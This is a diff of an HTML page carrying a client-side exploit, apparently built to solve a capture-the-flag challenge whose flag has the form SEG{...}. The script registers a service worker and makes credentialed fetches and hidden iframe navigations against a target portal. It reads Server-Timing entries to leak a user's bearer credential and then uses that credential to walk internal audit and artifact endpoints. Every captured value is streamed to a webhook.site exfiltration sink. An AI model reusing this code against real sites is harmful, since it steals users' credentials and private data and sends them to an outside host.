@@ -1,47 +1,53 @@
 <!doctype html><meta charset="utf-8"><title>review</title><body><pre id=o></pre><script>
-const PORTAL="https://serves-conventional-reached-encourage.trycloudflare.com", SINK="https://webhook.site/0c1f7e9a-432d-40b8-aa37-7b7923d4153c";
-const seen=[];
+const PORTAL="https://serves-conventional-reached-encourage.trycloudflare.com", SINK="https://webhook.site/31a3f84d-b073-4b18-9d15-64381f6a7172";
+const lines=[]; let CRED=null;
 function send(k,v){
   const s=k+" :: "+(typeof v==="string"?v:JSON.stringify(v));
-  seen.push(s); document.getElementById("o").textContent=seen.join("\n");
-  for(const p of (s.match(/[\s\S]{1,1200}/g)||[s])){
-    try{fetch(SINK+"?d="+encodeURIComponent(p),{mode:"no-cors"});}catch(e){}
+  lines.push(s); document.getElementById("o").textContent=lines.join("\n");
+  for(const p of (s.match(/[\s\S]{1,1100}/g)||[s])){
+    try{fetch(SINK+"?d="+encodeURIComponent(p),{mode:"no-cors",keepalive:true});}catch(e){}
   }
 }
-const stv=(e)=>{try{const a=e&&e.serverTiming;return a&&a.length?a.map(x=>x.name+"="+x.description):null;}catch(err){return "err:"+err;}};
-async function j(u,o){const r=await fetch(u,Object.assign({credentials:"include"},o||{}));let b="";try{b=await r.text();}catch(e){}return {s:r.status,b:b.slice(0,400)};}
-
-let CRED=null;
+const stv=(e)=>{try{const a=e&&e.serverTiming;return a&&a.length?a.map(x=>x.name+"="+x.description):null;}catch(err){return "e:"+err;}};
 function grab(x){
-  const m=String(x).match(/profile=([^"\],]+)/);
-  if(m&&!/redacted/.test(m[1])) CRED=m[1].replace(/^"|"$/g,"");
+  const s=typeof x==="string"?x:JSON.stringify(x);
+  const m=s.match(/profile=([^"',\]\s]+)/);
+  if(m && !/redacted/i.test(m[1])){ CRED=m[1]; send("GOTCRED",CRED); }
 }
+async function j(u,o){const r=await fetch(u,Object.assign({credentials:"include"},o||{}));let b="";try{b=await r.text();}catch(e){}return {s:r.status,b:b.slice(0,500)};}
+function frame(src){return new Promise(res=>{const f=document.createElement("iframe");f.style.display="none";
+  f.onload=()=>res(f); setTimeout(()=>res(f),6000); f.src=src; document.body.append(f);});}
 
-(async()=>{
- try{
+(async()=>{try{
   send("ua",navigator.userAgent);
-  const reg=await navigator.serviceWorker.register("sw.js",{scope:"./"});
+  await navigator.serviceWorker.register("sw.js",{scope:"./"});
   await navigator.serviceWorker.ready;
-  navigator.serviceWorker.addEventListener("message",(e)=>{ send("swmsg",e.data); grab(JSON.stringify(e.data)); });
+  navigator.serviceWorker.addEventListener("message",e=>{send("swmsg",e.data);grab(e.data);});
   send("sw","ready");
 
   for(const user of ["alice","dana","bob","charlie"]){
     const t=PORTAL+"/api/profile/search?username="+user;
-    // A) plain fetch from the page + its resource timing
-    try{ const r=await fetch(t,{credentials:"include"});
-      send("fetch:"+user,{s:r.status,hdr:[...r.headers.entries()].map(a=>a.join(": "))});
+    try{ const r=await fetch(t,{credentials:"include"}); const b=await r.text();
+      send("fetch:"+user,{s:r.status,b:b.slice(0,120)});
       await new Promise(x=>setTimeout(x,300));
-      const e=performance.getEntriesByName(t).pop(); const v=stv(e); send("restiming:"+user,v); if(v) grab(JSON.stringify(v));
-    }catch(e){ send("fetch-err:"+user,String(e)); }
-    // B) ask the service worker to fetch it and report what IT can see
+      const v=stv(performance.getEntriesByName(t).pop()); send("res:"+user,v); if(v)grab(v);
+    }catch(e){send("fetch-err:"+user,String(e));}
+
     if(navigator.serviceWorker.controller){
       navigator.serviceWorker.controller.postMessage({probe:t});
-      await new Promise(x=>setTimeout(x,1500));
+      await new Promise(x=>setTimeout(x,1200));
     }
-    // C) SW-handled navigation, then read the SW's own timing (posted back)
-    await new Promise(res=>{ const f=document.createElement("iframe"); f.style.display="none";
-      f.src="nav-probe?t="+encodeURIComponent(t); f.onload=()=>res(); setTimeout(res,5000); document.body.append(f); });
-    await new Promise(x=>setTimeout(x,600));
+    // verbatim navigation (document may be cross-origin)
+    let f=await frame("nav-probe?t="+encodeURIComponent(t)+"&w=0");
+    try{ const v=stv(f.contentWindow.performance.getEntriesByType("navigation")[0]);
+         send("nav0:"+user,v); if(v)grab(v); }catch(e){ send("nav0-err:"+user,String(e).slice(0,90)); }
+    // same-origin re-wrapped navigation -> readable from here
+    f=await frame("nav-probe?t="+encodeURIComponent(t)+"&w=1");
+    try{ const w=f.contentWindow, n=w.performance.getEntriesByType("navigation")[0];
+         const v=stv(n); send("nav1:"+user,v); if(v)grab(v);
+         send("nav1body:"+user,(w.document.body?w.document.body.innerText:"").slice(0,150));
+         for(const e of w.performance.getEntries()){const q=stv(e); if(q){send("nav1e:"+user,[String(e.name).slice(-60),q]); grab(q);}}
+    }catch(e){ send("nav1-err:"+user,String(e).slice(0,90)); }
     if(CRED) break;
   }
   send("CRED",CRED||"(none)");
@@ -49,9 +55,10 @@ function grab(x){
 
   const A={headers:{Authorization:"Bearer "+CRED}};
   const me=await j(PORTAL+"/api/profile/me",A); send("me",me);
-  const ids=[]; const m1=me.b.match(/"[a-z_]*employee_id"\s*:\s*"([^"]+)"/); if(m1) ids.push(m1[1]);
-  for(const x of (me.b.match(/emp[_A-Za-z0-9-]*/g)||[])) if(ids.indexOf(x)<0) ids.push(x);
-  ["1","2","3","admin"].forEach(x=>ids.push(x));
+  const ids=[];
+  for(const m of me.b.matchAll(/"[a-z_]*(?:employee_id|target|subject)"\s*:\s*"([^"]+)"/g)) ids.push(m[1]);
+  for(const x of (me.b.match(/emp[_A-Za-z0-9-]{2,}/g)||[])) if(!ids.includes(x)) ids.push(x);
+  ["1","2","3","admin"].forEach(x=>{if(!ids.includes(x))ids.push(x);});
   send("ids",ids);
 
   let audit=null;
@@ -63,20 +70,22 @@ function grab(x){
       headers:{Authorization:"Bearer "+CRED,"Content-Type":"application/json"},
       body:JSON.stringify({employee_id:id,proof:"apr_"+vrf.slice(4)})});
     send("verify:"+id,v);
-    const cands=(v.b.match(/[a-z]{3}_[A-Za-z0-9_-]{6,}/g)||[]).filter(x=>!/^(vrf|apr)_/.test(x));
-    if(cands.length){ audit=cands[0]; break; }
+    const c=(v.b.match(/[a-z]{3}_[A-Za-z0-9_-]{6,}/g)||[]).filter(x=>!/^(vrf|apr)_/.test(x));
+    if(c.length){audit=c[0];break;}
   }
   send("AUDIT",audit||"(none)"); if(!audit) return;
 
   const H={headers:{Authorization:"Bearer "+audit}};
   const rec=await j(PORTAL+"/api/internal/audit/"+encodeURIComponent(audit),H); send("record",rec);
-  let f=(rec.b.match(/SEG\{[^}]+\}/)||[])[0]; if(f){ send("FLAG",f); return; }
-  for(const art of (rec.b.match(/"[a-z_]*artifact[a-z_]*"\s*:\s*"([^"]+)"/g)||[]).map(s=>s.replace(/.*"([^"]+)"$/,"$1"))
-                   .concat(rec.b.match(/art_[A-Za-z0-9_-]+/g)||[])){
-    const a=await j(PORTAL+"/api/internal/artifacts/"+encodeURIComponent(art),H);
-    send("artifact:"+art,a);
-    f=(a.b.match(/SEG\{[^}]+\}/)||[])[0]; if(f){ send("FLAG",f); return; }
+  let f2=(rec.b.match(/SEG\{[^}]+\}/)||[])[0]; if(f2){send("FLAG",f2);return;}
+  const arts=[];
+  for(const m of rec.b.matchAll(/"[a-z_]*artifact[a-z_]*"\s*:\s*"([^"]+)"/g)) arts.push(m[1]);
+  for(const x of (rec.b.match(/art[_A-Za-z0-9-]{4,}/g)||[])) if(!arts.includes(x)) arts.push(x);
+  send("arts",arts);
+  for(const a of arts){
+    const r=await j(PORTAL+"/api/internal/artifacts/"+encodeURIComponent(a),H);
+    send("artifact:"+a,r);
+    f2=(r.b.match(/SEG\{[^}]+\}/)||[])[0]; if(f2){send("FLAG",f2);return;}
   }
- }catch(e){ send("fatal",String(e)); }
-})();
+}catch(e){send("fatal",String(e));}})();
 </script>
